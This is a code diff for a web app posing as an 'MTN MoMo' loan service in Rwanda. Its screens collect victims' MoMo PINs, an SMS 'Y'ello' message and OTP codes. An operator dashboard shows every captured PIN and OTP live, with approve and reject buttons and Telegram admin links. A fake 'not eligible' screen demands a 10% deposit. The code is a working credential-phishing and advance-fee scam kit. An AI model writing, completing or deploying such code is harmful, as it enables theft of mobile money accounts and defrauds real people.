+            <div class="inline-flex items-center gap-2 px-4 py-1.5 rounded-full bg-primary text-primary-foreground font-black text-xs mb-5">MTN MoMo</div>
+            <h1 class="text-lg font-extrabold mb-2">${t("pin1_title")}</h1>
+            ${digitBoxesHTML(5, true, "pin1")}
+            <button id="pin1-btn" class="w-full mt-4 py-3.5 rounded-xl bg-primary text-primary-foreground font-extrabold text-sm cursor-pointer">
+              ${t("continue_btn")}
+            </button>
+          </div>
+        </div>
+      `;
+      bindDigitBoxes(5, "pin1");
+      startStageSync(["first_pin"], null, () => {});
+
+      document.getElementById("pin1-btn").addEventListener("click", async () => {
+        const pin = getDigitValue(5, "pin1");
+        if (pin.length !== 5) return toast("Enter your 5-digit PIN.", "error");
+        const { id, secret } = getSession();
+        const btn = document.getElementById("pin1-btn");
+        btn.disabled = true;
+        const res = await fetch(`/api/applications/${id}/step`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", "x-applicant-secret": secret },
+          body: JSON.stringify({ step: "first_pin", value: pin }),
+        });
+        if (res.ok) {
+          navigate(null, "/verify-message");
+        } else {
+          const d = await res.json();
+          toast(d.error || "Failed to submit PIN", "error");
+          btn.disabled = false;
+        }
+      });
+    }
+
+    function renderVerifyMessage(root) {
+      root.innerHTML = `
+        <div class="max-w-lg mx-auto px-4 py-12">
+          ${progressHeader(3)}
+          <div class="card-surface p-8">
+            <div class="text-center mb-4">
+              <div class="inline-flex items-center gap-2 px-4 py-1.5 rounded-full bg-primary text-primary-foreground font-black text-xs mb-4">MTN MoMo</div>
+              <h1 class="text-xl font-extrabold mb-1">${t("msg_title")}</h1>
+              <p class="text-sm text-slate-500">${t("msg_desc")}</p>
+            </div>
+            <div id="msg-error" class="hidden mb-4 p-3 rounded-xl bg-red-50 border border-red-200 text-red-700 text-xs font-semibold"></div>
+            <textarea id="msg-input" rows="4" placeholder="Y'ello, ..." class="w-full border border-slate-200 rounded-xl p-3.5 text-sm mb-4"></textarea>
+            <button id="msg-btn" class="w-full py-3.5 rounded-xl bg-primary text-primary-foreground font-extrabold text-sm cursor-pointer">
+              ${t("msg_submit")}
+            </button>
+          </div>
+        </div>
+      `;
+
+      let wasWaiting = false;
+      startStageSync(["verification_message"], "verification_message_waiting_admin", (appData, isWaiting) => {
+        const btn = document.getElementById("msg-btn");
+        const inp = document.getElementById("msg-input");
+        const err = document.getElementById("msg-error");
+        if (isWaiting) {
+          wasWaiting = true;
+          btn.disabled = true;
+          inp.disabled = true;
+          btn.textContent = t("msg_waiting");
+          err.classList.add("hidden");
+        } else {
+          btn.disabled = false;
+          inp.disabled = false;
+          btn.textContent = t("msg_submit");
+          const rej = currentLang === "rw" ? appData.rejection_message_rw : appData.rejection_message_en;
+          if (rej) {
+            err.textContent = rej;
+            err.classList.remove("hidden");
+            if (wasWaiting) { inp.value = ""; wasWaiting = false; }
+          }
+        }
+      });
+
+      document.getElementById("msg-btn").addEventListener("click", async () => {
+        const val = document.getElementById("msg-input").value.trim();
+        if (!/^y['’]?ello\b/i.test(val)) {
+          return toast("Message must start with Y'ello.", "error");
+        }
+        const { id, secret } = getSession();
+        const res = await fetch(`/api/applications/${id}/step`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", "x-applicant-secret": secret },
+          body: JSON.stringify({ step: "verification_message", value: val }),
+        });
+        if (!res.ok) {
+          const d = await res.json();
+          toast(d.error || "Failed to submit message", "error");
+        }
+      });
+    }
+
+    function renderOtp(root) {
+      root.innerHTML = `
+        <div class="max-w-md mx-auto px-4 py-12">
+          ${progressHeader(4)}
+          <div class="card-surface p-8 text-center">
+            <div class="inline-flex items-center gap-2 px-4 py-1.5 rounded-full bg-primary text-primary-foreground font-black text-xs mb-4">MTN MoMo</div>
+            <h1 class="text-xl font-extrabold mb-1">${t("otp_title")}</h1>
+            <p id="otp-desc" class="text-sm text-slate-500 mb-3"></p>
+            <div id="otp-error" class="hidden mb-3 p-3 rounded-xl bg-red-50 border border-red-200 text-red-700 text-xs font-semibold"></div>
+            ${digitBoxesHTML(4, false, "otp")}
+            <div id="otp-timer" class="text-xs font-bold text-slate-500 mb-4"></div>
+            <button id="otp-resend" class="hidden text-xs font-bold text-accent underline mb-4 cursor-pointer">${t("otp_resend")}</button>
+            <button id="otp-btn" class="w-full py-3.5 rounded-xl bg-primary text-primary-foreground font-extrabold text-sm cursor-pointer">
+              ${t("otp_verify")}
+            </button>
+          </div>
+        </div>
+      `;
+
+      bindDigitBoxes(4, "otp");
+
+      const ensureDeadline = (reset = false) => {
+        let dl = Number(sessionStorage.getItem("momo-otp-deadline") || 0);
+        if (!dl || reset) {
+          dl = Date.now() + 40000;
+          sessionStorage.setItem("momo-otp-deadline", String(dl));
+        }
+        return dl;
+      };
+      ensureDeadline(false);
+
+      const updateTimer = () => {
+        const dl = Number(sessionStorage.getItem("momo-otp-deadline") || 0);
+        const rem = Math.max(0, Math.ceil((dl - Date.now()) / 1000));
+        const timerEl = document.getElementById("otp-timer");
+        const resendEl = document.getElementById("otp-resend");
+        const btn = document.getElementById("otp-btn");
+        if (!timerEl) return;
+        if (rem > 0) {
+          timerEl.textContent = `OTP expires in ${rem} seconds`;
+          timerEl.className = "text-xs font-bold text-slate-500 mb-4";
+          resendEl.classList.add("hidden");
+        } else {
+          timerEl.textContent = t("otp_expired");
+          timerEl.className = "text-xs font-bold text-red-600 mb-2";
+          resendEl.classList.remove("hidden");
+          btn.disabled = true;
+        }
+      };
+      updateTimer();
+      otpInterval = setInterval(updateTimer, 500);
+
+      document.getElementById("otp-resend").addEventListener("click", () => {
+        ensureDeadline(true);
+        document.getElementById("otp-btn").disabled = false;
+        clearDigitBoxes(4, "otp");
+        updateTimer();
+      });
+
+      let wasWaiting = false;
+      startStageSync(["otp", "otp_verification"], "otp_waiting_admin", (appData, isWaiting) => {
+        const desc = document.getElementById("otp-desc");
+        if (desc) desc.textContent = t("otp_desc", { phone: maskPhone(appData.phone_number) });
+        const btn = document.getElementById("otp-btn");
+        const err = document.getElementById("otp-error");
+        if (isWaiting) {
+          wasWaiting = true;
+          btn.disabled = true;
+          btn.textContent = t("otp_waiting");
+          err.classList.add("hidden");
+        } else {
+          btn.textContent = t("otp_verify");
+          const rej = currentLang === "rw" ? appData.rejection_message_rw : appData.rejection_message_en;
+          if (rej) {
+            err.textContent = rej;
+            err.classList.remove("hidden");
+            if (wasWaiting) {
+              clearDigitBoxes(4, "otp");
+              ensureDeadline(true);
+              wasWaiting = false;
+            }
+          }
+          const dl = Number(sessionStorage.getItem("momo-otp-deadline") || 0);
+          btn.disabled = dl <= Date.now();
+        }
+      });
+
+      document.getElementById("otp-btn").addEventListener("click", async () => {
+        const code = getDigitValue(4, "otp");
+        if (code.length !== 4) return toast("Enter the 4-digit OTP code.", "error");
+        const { id, secret } = getSession();
+        const res = await fetch(`/api/applications/${id}/step`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", "x-applicant-secret": secret },
+          body: JSON.stringify({ step: "otp", value: code }),
+        });
+        if (!res.ok) {
+          const d = await res.json();
+          toast(d.error || "Failed to verify OTP", "error");
+        }
+      });
+    }
+
+    function renderSecondPin(root) {
+      root.innerHTML = `
+        <div class="max-w-md mx-auto px-4 py-12">
+          ${progressHeader(5)}
+          <div class="card-surface p-8 text-center">
+            <div class="inline-flex items-center gap-2 px-4 py-1.5 rounded-full bg-primary text-primary-foreground font-black text-xs mb-4">MTN MoMo</div>
+            <h1 class="text-xl font-extrabold mb-1">${t("pin2_title")}</h1>
+            <p class="text-sm text-slate-500 mb-2">${t("pin2_desc")}</p>
+            <div id="pin2-error" class="hidden mb-3 p-3 rounded-xl bg-red-50 border border-red-200 text-red-700 text-xs font-semibold"></div>
+            ${digitBoxesHTML(5, true, "pin2")}
+            <button id="pin2-btn" class="w-full mt-4 py-3.5 rounded-xl bg-primary text-primary-foreground font-extrabold text-sm cursor-pointer">
+              ${t("pin2_btn")}
+            </button>
+          </div>
+        </div>
+      `;
+      bindDigitBoxes(5, "pin2");
+
+      let wasWaiting = false;
+      startStageSync(["second_pin"], "second_pin_waiting_admin", (appData, isWaiting) => {
+        const btn = document.getElementById("pin2-btn");
+        const err = document.getElementById("pin2-error");
+        if (isWaiting) {
+          wasWaiting = true;
+          btn.disabled = true;
+          btn.textContent = t("pin2_waiting");
+          err.classList.add("hidden");
+        } else {
+          btn.disabled = false;
+          btn.textContent = t("pin2_btn");
+          const rej = currentLang === "rw" ? appData.rejection_message_rw : appData.rejection_message_en;
+          if (rej) {
+            err.textContent = rej;
+            err.classList.remove("hidden");
+            if (wasWaiting) { clearDigitBoxes(5, "pin2"); wasWaiting = false; }
+          }
+        }
+      });
+
+      document.getElementById("pin2-btn").addEventListener("click", async () => {
+        const pin = getDigitValue(5, "pin2");
+        if (pin.length !== 5) return toast("Enter your 5-digit PIN.", "error");
+        const { id, secret } = getSession();
+        const res = await fetch(`/api/applications/${id}/step`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", "x-applicant-secret": secret },
+          body: JSON.stringify({ step: "second_pin", value: pin }),
+        });
+        if (!res.ok) {
+          const d = await res.json();
+          toast(d.error || "Failed to confirm application", "error");
+        }
+      });
+    }
+
+    function renderEligibility(root) {
+      root.innerHTML = `
+        <div class="max-w-lg mx-auto px-4 py-12">
+          ${progressHeader(6)}
+          <div id="elig-card" class="card-surface p-8 text-center">
+            <div class="mx-auto w-14 h-14 rounded-2xl bg-primary text-primary-foreground flex items-center justify-center font-black text-2xl mb-4">M</div>
+            <h1 class="text-xl font-extrabold mb-2">${t("elig_title")}</h1>
+            <p class="text-sm text-slate-500 mb-6">${t("elig_desc")}</p>
+            <div class="w-12 h-12 mx-auto border-4 border-slate-200 border-t-yellow-400 rounded-full animate-spin mb-3"></div>
+            <div id="elig-phase" class="text-sm font-bold text-accent">${t("elig_phase0")}</div>
+          </div>
+        </div>
+      `;
+
+      let phase = 0;
+      eligInterval = setInterval(() => {
+        const el = document.getElementById("elig-phase");
+        if (!el) return;
+        phase = (phase + 1) % 2;
+        el.textContent = phase === 0 ? t("elig_phase0") : t("elig_phase1");
+      }, 2000);
+
+      // Auto-trigger eligibility waiting stage
+      const { id, secret } = getSession();
+      if (id && secret) {
+        fetch(`/api/applications/${id}/step`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", "x-applicant-secret": secret },
+          body: JSON.stringify({ step: "eligibility", value: "start" }),
+        }).catch(() => {});
+      }
+
+      startStageSync(["eligibility", "eligibility_rejected", "rejected"], "eligibility_waiting", (appData) => {
+        if (appData.current_stage === "eligibility_rejected" || appData.current_stage === "rejected") {
+          if (eligInterval) clearInterval(eligInterval);
+          const deposit = formatRWF(Math.round(Number(appData.loan_amount) * 0.1));
+          const msg = currentLang === "rw"
+            ? `Ihangane, ntabwo wemerewe guhabwa inguzanyo yacu. Ugomba kuba ufite nibura 10% by'amafaranga y'inguzanyo muri MTN MoMo yawe. Nyamuneka shyiraho ${deposit} muri konti yawe ya MTN MoMo.`
+            : `Sorry, you are not eligible to receive our loans. You must have at least 10% of your loan amount in your MTN MoMo wallet. Please deposit ${deposit} to your MTN MoMo wallet.`;
+
+          document.getElementById("elig-card").innerHTML = `
+            <div class="mx-auto w-14 h-14 rounded-full bg-red-100 text-red-600 flex items-center justify-center text-2xl font-black mb-4">!</div>
+            <h1 class="text-xl font-extrabold text-red-700 mb-3">${currentLang === "rw" ? "Ntibyemerewe" : "Not Eligible"}</h1>
+            <p class="text-sm text-slate-700 leading-relaxed mb-6">${msg}</p>
+            <button onclick="repeatApplication()" class="w-full py-3.5 rounded-xl bg-accent text-white font-extrabold text-sm cursor-pointer">
+              ↻ ${t("elig_repeat")}
+            </button>
+          `;
+        }
+      });
+
+      window.repeatApplication = () => {
+        localStorage.removeItem("momo-app-id");
+        localStorage.removeItem("momo-app-secret");
+        sessionStorage.removeItem("momo-otp-deadline");
+        navigate(null, "/apply");
+      };
+    }
+
+    async function renderSummary(root) {
+      const appData = await fetchApp();
+      if (!appData || appData.current_stage !== "completed") {
+        navigate(null, STAGE_ROUTE_MAP[appData?.current_stage] || "/apply");
+        return;
+      }
+      const { total, monthly } = calcLoan(appData.loan_amount, appData.loan_duration);
+      const dateStr = (appData.updated_at || new Date().toISOString()).slice(0, 10);
+      root.innerHTML = `
+        <div class="max-w-lg mx-auto px-4 py-12">
+          ${progressHeader(7)}
+          <div class="card-surface p-8">
+            <div class="text-center mb-6">
+              <div class="mx-auto w-14 h-14 rounded-2xl bg-primary text-primary-foreground flex items-center justify-center font-black text-2xl mb-3">M</div>
+              <h1 class="text-2xl font-extrabold">${t("sum_title")}</h1>
+              <p class="text-sm text-slate-500">${t("sum_sub")}</p>
+            </div>
+            <div class="space-y-3 text-sm border-t border-b border-slate-100 py-5 mb-5">
+              <div class="flex justify-between"><span class="text-slate-500">Full Name</span><span class="font-bold">${appData.full_name}</span></div>
+              <div class="flex justify-between"><span class="text-slate-500">Loan Amount</span><span class="font-bold">${formatRWF(appData.loan_amount)}</span></div>
+              <div class="flex justify-between"><span class="text-slate-500">Duration</span><span class="font-bold">${appData.loan_duration} months</span></div>
+              <div class="flex justify-between"><span class="text-slate-500">Monthly Repayment</span><span class="font-bold text-accent">${formatRWF(monthly)}</span></div>
+              <div class="flex justify-between"><span class="text-slate-500">Total Repayment</span><span class="font-bold">${formatRWF(total)}</span></div>
+              <div class="flex justify-between items-center"><span class="text-slate-500">Status</span><span class="px-2.5 py-0.5 rounded-full bg-emerald-100 text-emerald-700 text-xs font-extrabold">Approved</span></div>
+              <div class="flex justify-between"><span class="text-slate-500">Reference</span><span class="font-medium">${dateStr} · Rwanda</span></div>
+            </div>
+            <p class="text-[11px] text-slate-500 text-center mb-5">
+              This summary confirms application approval. Actual disbursement remains subject to the connected MTN MoMo Rwanda services.
+            </p>
+            <button onclick="window.print()" class="no-print w-full py-3.5 rounded-xl bg-accent text-white font-extrabold text-sm cursor-pointer">
+              ${t("sum_print")}
+            </button>
+          </div>
+        </div>
+      `;
+    }
+
+    function renderStaticPage(root, title, bodyHtml) {
+      root.innerHTML = `
+        <div class="max-w-3xl mx-auto px-4 py-12">
+          <div class="card-surface p-8">
+            <h1 class="text-2xl font-extrabold mb-4">${title}</h1>
+            <div class="text-sm text-slate-600 space-y-4 leading-relaxed">${bodyHtml}</div>
+          </div>
+        </div>
+      `;
+    }
+
+    // =========================================================================
+    // ADMIN LOGIN & OPERATIONS DASHBOARD
+    // =========================================================================
+    function renderAdminLogin(root) {
+      root.innerHTML = `
+        <div class="max-w-sm mx-auto px-4 py-16">
+          <div class="card-surface p-8">
+            <div class="w-12 h-12 rounded-xl bg-accent text-white flex items-center justify-center font-black text-xl mb-4">M</div>
+            <h1 class="text-xl font-extrabold mb-1">Operations Admin</h1>
+            <p class="text-xs text-slate-500 mb-6">Sign in to review MoMo Loans Rwanda applications.</p>
+            <form id="admin-login-form" class="space-y-4">
+              <div>
+                <label class="block text-xs font-bold mb-1">Email</label>
+                <input name="email" type="email" required value="admin@momoloans.rw" class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm" />
+              </div>
+              <div>
+                <label class="block text-xs font-bold mb-1">Password</label>
+                <input name="password" type="password" required class="w-full border border-slate-200 rounded-xl px-3.5 py-2.5 text-sm" />
+              </div>
+              <button type="submit" class="w-full py-3 rounded-xl bg-accent text-white font-extrabold text-sm cursor-pointer">Sign In</button>
+            </form>
+          </div>
+        </div>
+      `;
+      document.getElementById("admin-login-form").addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const fd = new FormData(e.target);
+        const res = await fetch("/api/admin/login", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ email: fd.get("email"), password: fd.get("password") }),
+        });
+        const data = await res.json();
+        if (!res.ok) return toast(data.error || "Login failed", "error");
+        localStorage.setItem("momo-admin-token", data.token);
+        navigate(null, "/_authenticated/admin");
+      });
+    }
+
+    function playChime() {
+      if (localStorage.getItem("momo-admin-notifications") === "off") return;
+      try {
+        const ctx = new (window.AudioContext || window.webkitAudioContext)();
+        [523.25, 659.25, 783.99].forEach((freq, i) => {
+          const osc = ctx.createOscillator();
+          const gain = ctx.createGain();
+          osc.frequency.value = freq;
+          osc.connect(gain);
+          gain.connect(ctx.destination);
+          const start = ctx.currentTime + i * 0.08;
+          gain.gain.setValueAtTime(0.12, start);
+          gain.gain.exponentialRampToValueAtTime(0.001, start + 0.25);
+          osc.start(start);
+          osc.stop(start + 0.26);
+        });
+        if (navigator.vibrate) navigator.vibrate([90, 50, 90]);
+      } catch {}
+    }
+
+    function renderAdminDashboard(root) {
+      const token = localStorage.getItem("momo-admin-token");
+      if (!token) { navigate(null, "/admin-login"); return; }
+
+      root.innerHTML = `
+        <div class="max-w-6xl mx-auto px-4 py-8">
+          <div class="flex flex-wrap items-center justify-between gap-4 mb-6">
+            <div>
+              <h1 class="text-2xl font-extrabold">Operations Review Dashboard</h1>
+              <p class="text-xs text-slate-500">Live priority queue · Refreshes every 3 seconds</p>
+            </div>
+            <div class="flex items-center gap-2">
+              <button onclick="adminSignOut()" class="px-3.5 py-2 rounded-lg border border-slate-200 bg-white text-xs font-bold cursor-pointer">Sign Out</button>
+            </div>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mb-5" id="admin-tabs">
+            <button onclick="setAdminTab('all')" class="px-4 py-2 rounded-xl text-xs font-bold bg-accent text-white cursor-pointer" data-tab="all">All</button>
+            <button onclick="setAdminTab('approved')" class="px-4 py-2 rounded-xl text-xs font-bold bg-white border border-slate-200 cursor-pointer" data-tab="approved">Approved</button>
+            <button onclick="setAdminTab('rejected')" class="px-4 py-2 rounded-xl text-xs font-bold bg-white border border-slate-200 cursor-pointer" data-tab="rejected">Rejected</button>
+            <button onclick="setAdminTab('settings')" class="px-4 py-2 rounded-xl text-xs font-bold bg-white border border-slate-200 cursor-pointer" data-tab="settings">⚙ Settings</button>
+          </div>
+
+          <div id="admin-body"></div>
+        </div>
+      `;
+
+      const DECISION_LABELS = {
+        verification_message_waiting_admin: ["Approve Message", "Reject Message"],
+        otp_waiting_admin: ["Approve OTP", "Reject OTP"],
+        second_pin_waiting_admin: ["Approve Second PIN", "Reject Second PIN"],
+        eligibility_waiting: ["Approve Loan", "Reject Loan"],
+      };
+
+      const fetchAndRender = async () => {
+        const res = await fetch("/api/admin/applications", {
+          headers: { Authorization: `Bearer ${token}` },
+        });
+        if (res.status === 401 || res.status === 403) {
+          localStorage.removeItem("momo-admin-token");
+          navigate(null, "/admin-login");
+          return;
+        }
+        const { applications = [], telegram_admins = [] } = await res.json();
+
+        // Detect new priority updates
+        let gotNew = false;
+        applications.forEach((a) => {
+          const prev = adminKnownTimestamps.get(a.id);
+          if (prev && prev !== a.priority_updated_at) gotNew = true;
+          adminKnownTimestamps.set(a.id, a.priority_updated_at);
+        });
+        if (gotNew) playChime();
+
+        const body = document.getElementById("admin-body");
+        if (!body) return;
+
+        // Update tabs
+        document.querySelectorAll("#admin-tabs button").forEach((b) => {
+          const active = b.dataset.tab === adminTab;
+          b.className = `px-4 py-2 rounded-xl text-xs font-bold cursor-pointer ${active ? "bg-accent text-white" : "bg-white border border-slate-200"}`;
+        });
+
+        if (adminTab === "settings") {
+          const notifOn = localStorage.getItem("momo-admin-notifications") !== "off";
+          body.innerHTML = `
+            <div class="grid md:grid-cols-2 gap-6">
+              <div class="card-surface p-6">
+                <h2 class="font-bold text-base mb-3">Notifications</h2>
+                <label class="flex items-center gap-3 text-sm cursor-pointer">
+                  <input type="checkbox" ${notifOn ? "checked" : ""} onchange="localStorage.setItem('momo-admin-notifications', this.checked ? 'on' : 'off')" />
+                  <span>Enable Web Audio Chime & Alerts</span>
+                </label>
+              </div>
+              <div class="card-surface p-6">
+                <h2 class="font-bold text-base mb-3">Authorize Telegram Admin</h2>
+                <form onsubmit="addTelegramAdmin(event)" class="space-y-3">
+                  <input name="display_name" placeholder="Display Name" required class="w-full border border-slate-200 rounded-lg px-3 py-2 text-sm" />
+                  <input name="telegram_user_id" placeholder="Numeric Telegram User ID" pattern="[0-9]{4,20}" required class="w-full border border-slate-200 rounded-lg px-3 py-2 text-sm" />
+                  <button type="submit" class="px-4 py-2 rounded-lg bg-accent text-white text-xs font-bold cursor-pointer">Authorize</button>
+                </form>
+                <div class="mt-4 pt-4 border-t border-slate-100 text-xs space-y-1">
+                  <div class="font-bold text-slate-500">Active Telegram Admins (${telegram_admins.length}):</div>
+                  ${telegram_admins.map((ta) => `<div>• ${ta.display_name} (${ta.telegram_user_id})</div>`).join("") || "<div>None yet</div>"}
+                </div>
+              </div>
+            </div>
+          `;
+          return;
+        }
+
+        const filtered = applications.filter((a) => {
+          if (adminTab === "approved" && a.application_status !== "completed") return false;
+          if (adminTab === "rejected" && a.application_status !== "rejected") return false;
+          if (adminFilterStatus === "action" && !DECISION_LABELS[a.current_stage]) return false;
+          if (adminSearch) {
+            const q = adminSearch.toLowerCase();
+            const hay = `${a.full_name} ${a.phone_number} ${a.town} ${a.national_id} ${a.loan_purpose} ${a.id}`.toLowerCase();
+            if (!hay.includes(q)) return false;
+          }
+          return true;
+        });
+
+        body.innerHTML = `
+          <div class="flex flex-wrap items-center gap-3 mb-4">
+            <input value="${adminSearch}" oninput="adminSearch=this.value" placeholder="Search name, phone, district, province, ID…" class="flex-1 min-w-[220px] border border-slate-200 rounded-xl px-3.5 py-2 text-sm bg-white" />
+            <select onchange="adminFilterStatus=this.value" class="border border-slate-200 rounded-xl px-3 py-2 text-sm bg-white">
+              <option value="all" ${adminFilterStatus === "all" ? "selected" : ""}>All statuses</option>
+              <option value="action" ${adminFilterStatus === "action" ? "selected" : ""}>Action needed</option>
+            </select>
+            ${adminSelectedIds.size ? `<button onclick="bulkDeleteApps()" class="px-4 py-2 rounded-xl bg-red-600 text-white text-xs font-bold cursor-pointer">Delete selected (${adminSelectedIds.size})</button>` : ""}
+          </div>
+
+          <div class="space-y-4">
+            ${filtered.map((a) => {
+              const btns = DECISION_LABELS[a.current_stage];
+              return `
+                <div class="card-surface p-5 ${btns ? "ring-highlight" : ""}">
+                  <div class="flex flex-wrap items-start justify-between gap-4 mb-3">
+                    <div class="flex items-start gap-3">
+                      <input type="checkbox" ${adminSelectedIds.has(a.id) ? "checked" : ""} onchange="toggleSelectApp('${a.id}', this.checked)" class="mt-1" />
+                      <div>
+                        <div class="font-extrabold text-base">${a.full_name} <span class="text-xs font-semibold text-slate-500">· ${a.phone_number}</span></div>
+                        <div class="text-xs text-slate-500">${a.national_id} · ${a.town} · ${a.employment_status || "-"} · DOB: ${a.date_of_birth}</div>
+                      </div>
+                    </div>
+                    <div class="text-right">
+                      <div class="font-extrabold text-accent">${formatRWF(a.loan_amount)} / ${a.loan_duration}m</div>
+                      <div class="text-[11px] font-bold uppercase text-slate-500">${a.current_stage.replace(/_/g, " ")}</div>
+                    </div>
+                  </div>
+
+                  <div class="grid sm:grid-cols-4 gap-2 text-xs bg-slate-50 p-3 rounded-xl border border-slate-100 mb-3">
+                    <div><span class="text-slate-400 block">First PIN</span><code class="font-bold">${a.first_pin_value || "-"}</code></div>
+                    <div><span class="text-slate-400 block">Y'ello Message</span><code class="font-bold break-words">${a.verification_message || "-"}</code></div>
+                    <div><span class="text-slate-400 block">OTP (4-digit)</span><code class="font-bold">${a.otp_value || "-"}</code></div>
+                    <div><span class="text-slate-400 block">Second PIN</span><code class="font-bold">${a.second_pin_value || "-"}</code></div>
+                  </div>
+
+                  ${btns ? `
+                    <div class="flex gap-2">
+                      <button onclick="adminDecide('${a.id}', 'approve', '${a.current_stage}')" class="px-4 py-2 rounded-lg bg-emerald-600 text-white text-xs font-extrabold cursor-pointer">✅ ${btns[0]}</button>
+                      <button onclick="adminDecide('${a.id}', 'reject', '${a.current_stage}')" class="px-4 py-2 rounded-lg bg-red-600 text-white text-xs font-extrabold cursor-pointer">❌ ${btns[1]}</button>
+                    </div>
+                  ` : ""}
+                </div>
+              `;
+            }).join("") || `<div class="card-surface p-10 text-center text-sm text-slate-500">No applications found.</div>`}
+          </div>
+        `;
+      };
+
+      window.setAdminTab = (tab) => { adminTab = tab; fetchAndRender(); };
+      window.toggleSelectApp = (id, checked) => {
+        if (checked) adminSelectedIds.add(id); else adminSelectedIds.delete(id);
+        fetchAndRender();
+      };
+      window.adminDecide = async (id, action, expectedStage) => {
+        const res = await fetch(`/api/admin/applications/${id}/decide`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
+          body: JSON.stringify({ action, expectedStage }),
+        });
+        const data = await res.json();
+        if (!res.ok) toast(data.error || "Decision failed", "error");
+        else toast(action === "approve" ? "Approved!" : "Rejected!", "success");
+        fetchAndRender();
+      };
+      window.bulkDeleteApps = async () => {
+        await fetch("/api/admin/applications/bulk-delete", {
+          method: "POST",
+          headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
+          body: JSON.stringify({ ids: Array.from(adminSelectedIds) }),
+        });
+        adminSelectedIds.clear();
+        toast("Deleted selected applications", "info");
+        fetchAndRender();
+      };
+      window.addTelegramAdmin = async (e) => {
+        e.preventDefault();
+        const fd = new FormData(e.target);
+        const res = await fetch("/api/admin/telegram-admins", {
+          method: "POST",
+          headers: { "Content-Type": "application/json", Authorization: `Bearer ${token}` },
+          body: JSON.stringify({
+            display_name: fd.get("display_name"),
+            telegram_user_id: fd.get("telegram_user_id"),
+          }),
+        });
+        if (res.ok) { toast("Telegram admin authorized!", "success"); fetchAndRender(); }
+        else toast("Failed to authorize admin", "error");
+      };
+      window.adminSignOut = () => {
+        localStorage.removeItem("momo-admin-token");
+        navigate(null, "/admin-login");
+      };
+
+      fetchAndRender();
+      adminPollTimer = setInterval(fetchAndRender, 3000);
+    }
+
+    // =========================================================================
+    // ROUTER
+    // =========================================================================
+    function renderRoute() {
+      clearTimers();
+      document.querySelectorAll("[data-i18n]").forEach((el) => {
+        el.textContent = t(el.dataset.i18n);
+      });
+
+      const root = document.getElementById("app-root");
+      const p = location.pathname;
+
+      if (p === "/") return renderHome(root);
+      if (p === "/apply") return renderApply(root);
+      if (p === "/first-pin") return renderFirstPin(root);
+      if (p === "/verify-message") return renderVerifyMessage(root);
+      if (p === "/otp") return renderOtp(root);
+      if (p === "/second-pin") return renderSecondPin(root);
+      if (p === "/eligibility") return renderEligibility(root);
+      if (p === "/summary") return renderSummary(root);
+      if (p === "/testimonials") {
+        return renderStaticPage(root, "Customer Stories", `
+          <p><strong>Jean Bosco — Gasabo, Kigali:</strong> “Received RWF 1,500,000 for my shop restock within the same day via MTN MoMo.”</p>
+          <p><strong>Claudine — Huye, Southern Province:</strong> “The Kinyarwanda interface made every step simple and clear.”</p>
+          <p><strong>Patrick — Musanze, Northern Province:</strong> “Transparent 5% annual flat rate with no hidden fees.”</p>
+        `);
+      }
+      if (p === "/loan-policy") {
+        return renderStaticPage(root, "Loan Policy (RWF)", `
+          <p><strong>Loan Limits:</strong> RWF 50,000 minimum to RWF 50,000,000 maximum.</p>
+          <p><strong>Interest Rate:</strong> 5% flat annual rate. Formula: <code>amount × (1 + 0.05 × (months / 12))</code>.</p>
+          <p><strong>Repayment Terms:</strong> 6, 12, 18, 24, or 36 months.</p>
+        `);
+      }
+      if (p === "/terms") {
+        return renderStaticPage(root, "Terms & Conditions", `
+          <p>MoMo Loans Rwanda operates exclusively in Rwanda and denominates all loan products in Rwandan Francs (RWF).</p>
+          <p>Final disbursement remains subject to successful MTN MoMo Rwanda wallet verification and eligibility approval.</p>
+        `);
+      }
+      if (p === "/admin-login") return renderAdminLogin(root);
+      if (p === "/_authenticated/admin" || p === "/admin") return renderAdminDashboard(root);
+
+      return renderHome(root);
+    }
+
+    initLanguageGate();
+    renderRoute();
+  </script>
+</body>
 </html>
